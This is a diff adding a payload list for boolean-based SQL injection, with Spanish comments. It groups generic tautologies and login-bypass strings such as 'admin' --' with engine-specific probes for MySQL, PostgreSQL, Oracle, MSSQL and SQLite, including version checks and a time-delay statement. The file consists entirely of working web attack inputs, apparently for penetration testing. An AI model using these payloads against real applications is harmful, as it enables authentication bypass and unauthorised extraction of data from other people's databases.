@@ -1,0 +1,65 @@
+# SQL Injection - Boolean Based
+# Se usan para inferir datos observando cambios en la respuesta (true/false)
+# segun si la condicion inyectada es verdadera o falsa.
+
+## --- Genericos (aplican a casi cualquier motor) ---
+' OR '1'='1
+' OR '1'='1' --
+' OR '1'='1' #
+' OR '1'='1'/*
+" OR "1"="1
+" OR "1"="1" --
+') OR ('1'='1
+') OR ('1'='1' --
+' OR 1=1 --
+' OR 1=1#
+' AND 1=1 --
+' AND 1=2 --
+admin' --
+admin' #
+admin'/*
+' OR 'x'='x
+' OR 'a'='a
+1' OR '1'='1
+1 OR 1=1
+' OR '' = '
+
+## --- MySQL ---
+' OR 1=1 LIMIT 1 -- -
+' AND 1=1 -- -
+' AND 1=2 -- -
+' OR (SELECT '1'='1') -- -
+' OR IF(1=1,'true','false') -- -
+' OR EXISTS(SELECT 1) -- -
+' OR (SELECT SUBSTRING(@@version,1,1))='5' -- -
+' OR 1=1 PROCEDURE ANALYSE(1,1) -- -
+
+## --- PostgreSQL ---
+' OR 1=1 --
+' AND 1=1 --
+' AND 1=2 --
+' OR (SELECT CAST(1 AS INT))=1 --
+' OR (SELECT TRUE) --
+'; SELECT CASE WHEN (1=1) THEN 1 ELSE 0 END --
+
+## --- Oracle ---
+' OR '1'='1
+' OR 1=1 --
+' AND 1=1 --
+' AND 1=2 --
+' OR (SELECT 1 FROM DUAL)=1 --
+' OR EXISTS(SELECT 1 FROM DUAL) --
+
+## --- MSSQL ---
+' OR 1=1 --
+' AND 1=1 --
+' AND 1=2 --
+' OR (SELECT 1)=1 --
+' OR 1=1;--
+'; IF (1=1) WAITFOR DELAY '0:0:0' --
+
+## --- SQLite ---
+' OR 1=1 --
+' AND 1=1 --
+' AND 1=2 --
+' OR (SELECT 1)=1 --
